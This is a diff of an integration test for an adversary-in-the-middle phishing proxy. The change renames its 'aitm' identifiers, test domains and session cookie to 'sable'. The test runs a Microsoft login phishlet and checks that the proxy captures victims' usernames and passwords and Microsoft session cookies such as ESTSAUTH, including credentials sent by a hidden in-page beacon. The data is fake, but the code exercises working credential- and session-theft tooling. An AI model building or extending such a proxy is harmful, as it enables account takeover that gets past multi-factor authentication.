@@ -42,10 +42,10 @@ const db = openDb(dbFile);
 if (!['sqlite', 'memory'].includes(db.kind)) fail(`unexpected store kind ${db.kind}`);
 
 const now = Date.now();
-db.ensureSession({ sessionId: 'unit1', phishlet: 'microsoft', host: 'login.aitm.test', at: now, ip: '10.0.0.1', ua: 'UA/1', referer: 'https://lure.example/x' });
+db.ensureSession({ sessionId: 'unit1', phishlet: 'microsoft', host: 'login.sable.test', at: now, ip: '10.0.0.1', ua: 'UA/1', referer: 'https://lure.example/x' });
 db.addCapture({ sessionId: 'unit1', at: now, kind: 'credential', name: 'username', value: 'alice@contoso.com', source: 'body_form', phishlet: 'microsoft' });
 db.addCapture({ sessionId: 'unit1', at: now, kind: 'credential', name: 'password', value: 'Hunter2!', source: 'body_form', phishlet: 'microsoft' });
-db.addSnapshot({ sessionId: 'unit1', at: now, reason: 'credential', cookies: [{ name: 'ESTSAUTH', value: 'x', domain: 'aitm.test', path: '/' }] });
+db.addSnapshot({ sessionId: 'unit1', at: now, reason: 'credential', cookies: [{ name: 'ESTSAUTH', value: 'x', domain: 'sable.test', path: '/' }] });
 
 const back = db.getSession('unit1');
 if (!back) fail('session did not round-trip');
@@ -72,8 +72,8 @@ const jsonView = {
 };
 
 const jar = new CookieJar();
-jar.store('ESTSAUTH=jarvalue; Path=/; Secure; Domain=aitm.test', {
-  baseDomain: 'aitm.test', phishHost: 'login.aitm.test',
+jar.store('ESTSAUTH=jarvalue; Path=/; Secure; Domain=sable.test', {
+  baseDomain: 'sable.test', phishHost: 'login.sable.test',
   origHost: 'login.microsoftonline.com', origDomains: ['microsoftonline.com']
 });
 
@@ -121,7 +121,7 @@ const liveStore = openDb(liveDb);
 
 const doc = {
   name: 'microsoft',
-  base_domain: 'aitm.test',
+  base_domain: 'sable.test',
   proxy_hosts: [
     { orig_sub: 'login', domain: 'microsoftonline.com', phish_sub: 'login', landing: '/common/login' }
   ],
@@ -151,16 +151,16 @@ const server = new ProxyServer({
 await server.start();
 
 const caPem = path.join(certDir, 'ca.pem');
-const base = ['--resolve', 'login.aitm.test:18444:127.0.0.1', '--cacert', caPem, '--ssl-no-revoke',
+const base = ['--resolve', 'login.sable.test:18444:127.0.0.1', '--cacert', caPem, '--ssl-no-revoke',
   '--silent', '--show-error', '--max-time', '60', '--compressed'];
 
 // Prime a session (gets the proxy's session cookie + an M365 esctx).
 const prime = await curl([...base, '-D', path.join(ROOT, '.tmp', 'h4.txt'), '-o', path.join(ROOT, '.tmp', 'b4.html'),
-  '-c', path.join(ROOT, '.tmp', 'jar4.txt'), 'https://login.aitm.test:18444/']);
+  '-c', path.join(ROOT, '.tmp', 'jar4.txt'), 'https://login.sable.test:18444/']);
 if (prime.code !== 0) fail(`priming request failed: ${prime.err}`);
 
 const jarText = fs.readFileSync(path.join(ROOT, '.tmp', 'jar4.txt'), 'utf8');
-if (!jarText.includes('__aitm_sid')) fail('proxy session cookie was not set');
+if (!jarText.includes('__sable_sid')) fail('proxy session cookie was not set');
 if (!/esctx/i.test(jarText)) fail('upstream cookies did not land in the browser jar');
 
 // Post credentials. Upstream may reject them (they are fake), but capture runs
@@ -169,7 +169,7 @@ const post = await curl([...base, '-b', path.join(ROOT, '.tmp', 'jar4.txt'), '-c
   '-X', 'POST', '-H', 'Content-Type: application/x-www-form-urlencoded',
   '--data', 'loginfmt=alice%40contoso.com&passwd=Hunter2%21&canary=1',
   '-o', path.join(ROOT, '.tmp', 'b4p.html'), '-w', '%{http_code}',
-  'https://login.aitm.test:18444/common/login']);
+  'https://login.sable.test:18444/common/login']);
 if (post.code !== 0) fail(`credential post failed: ${post.err}`);
 
 const sessions = liveStore.listSessions({ limit: 10 });
@@ -194,14 +194,14 @@ if (setCookieCount < 2) fail(`expected proxy + upstream Set-Cookie, got ${setCoo
 const tail = liveStore.requestLog(20);
 if (tail.length === 0) fail('request log is empty');
 
-// The DOM-hook beacon path: a JS-rendered frontend posts JSON to /.aitm/beacon
+// The DOM-hook beacon path: a JS-rendered frontend posts JSON to /.sable/beacon
 // instead of submitting a form. A *different* victim, so the dedupe window of
 // the first session cannot mask it.
 const beaconSession = 'beacon-session-0001';
 const beaconRes = await curl([...base, '-X', 'POST', '-H', 'Content-Type: application/json',
-  '-H', `Cookie: __aitm_sid=${beaconSession}`,
-  '--data', JSON.stringify({ reason: 'submit', step: 'password', username: 'bob@contoso.com', password: 'S3cret!', url: 'https://mslogin.aitm.test/' }),
-  '-o', 'NUL', '-w', '%{http_code}', 'https://login.aitm.test:18444/.aitm/beacon']);
+  '-H', `Cookie: __sable_sid=${beaconSession}`,
+  '--data', JSON.stringify({ reason: 'submit', step: 'password', username: 'bob@contoso.com', password: 'S3cret!', url: 'https://mslogin.sable.test/' }),
+  '-o', 'NUL', '-w', '%{http_code}', 'https://login.sable.test:18444/.sable/beacon']);
 if (beaconRes.code !== 0) fail(`beacon post failed: ${beaconRes.err}`);
 if (beaconRes.out.trim() !== '204') fail(`beacon returned ${beaconRes.out.trim()}, expected 204`);
 
@@ -216,9 +216,9 @@ if (beaconDetail.captures.find((c) => c.name === 'username').value !== 'bob@cont
 
 // Beaconing the same values again inside the dedupe window must not duplicate.
 await curl([...base, '-X', 'POST', '-H', 'Content-Type: application/json',
-  '-H', `Cookie: __aitm_sid=${beaconSession}`,
+  '-H', `Cookie: __sable_sid=${beaconSession}`,
   '--data', JSON.stringify({ reason: 'blur', username: 'bob@contoso.com', password: 'S3cret!' }),
-  '-o', 'NUL', 'https://login.aitm.test:18444/.aitm/beacon']);
+  '-o', 'NUL', 'https://login.sable.test:18444/.sable/beacon']);
 const afterDedupe = liveStore.getSession(beaconSession);
 if (afterDedupe.captures.length !== beaconDetail.captures.length) {
   fail(`dedupe failed: ${beaconDetail.captures.length} -> ${afterDedupe.captures.length}`);
@@ -226,8 +226,8 @@ if (afterDedupe.captures.length !== beaconDetail.captures.length) {
 
 // A malformed beacon must 204, not 500.
 const junkBeacon = await curl([...base, '-X', 'POST', '-H', 'Content-Type: application/json',
-  '-H', `Cookie: __aitm_sid=${beaconSession}`, '--data', '<not json>',
-  '-o', 'NUL', '-w', '%{http_code}', 'https://login.aitm.test:18444/.aitm/beacon']);
+  '-H', `Cookie: __sable_sid=${beaconSession}`, '--data', '<not json>',
+  '-o', 'NUL', '-w', '%{http_code}', 'https://login.sable.test:18444/.sable/beacon']);
 if (junkBeacon.out.trim() !== '204') fail(`junk beacon returned ${junkBeacon.out.trim()}`);
 
 const totalSessions = liveStore.count();
